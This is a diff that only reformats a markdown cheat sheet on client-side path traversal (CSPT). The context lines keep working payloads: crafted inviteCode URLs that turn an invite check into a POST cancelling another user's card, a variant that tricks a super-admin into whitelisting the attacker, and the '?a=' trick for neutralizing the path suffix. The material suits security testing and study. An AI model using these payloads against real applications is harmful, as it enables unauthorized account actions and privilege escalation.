@@ -11,6 +11,7 @@ CSPT: JS constructs backend API URLs from unsanitized user input → path traver
 Normal: `POST /invite/123456789/check`
 
 Traversal:
+
 ```text
 https://example.com/signup/invite?email=foo@bar.com&inviteCode=123456789/../../../cards/123e4567-e89b-42d3-a456-556642440000/cancel?a=
 ```
@@ -18,15 +19,18 @@ https://example.com/signup/invite?email=foo@bar.com&inviteCode=123456789/../../.
 `?a=` neutralizes trailing `/check` → becomes ignored query param.
 
 Result:
+
 ```http
 POST /cards/123e4567-e89b-42d3-a456-556642440000/cancel?a=/check HTTP/1.1
 X-Xsrf-Token: MY-CSRF-TOKEN
 ```
 
 **Privilege escalation variant:**
+
 ```
 inviteCode=123456789/../../../admin/whitelist-email?a=
 ```
+
 Super-admin clicks → whitelists attacker.
 
 ### `?a=` suffix-neutralization trick
@@ -61,7 +65,7 @@ Best candidates: empty-body endpoints, endpoints accepting `{"email":"..."}`, en
 ### Sources
 
 | Source type | Example | Trigger |
-| ---|---|---|
+| --- | --- | --- |
 | URL query parameter | `?id=value` | Page load / user action |
 | URL fragment | `#value` | Page load |
 | Path parameter | `/resource/value/details` | Navigation |
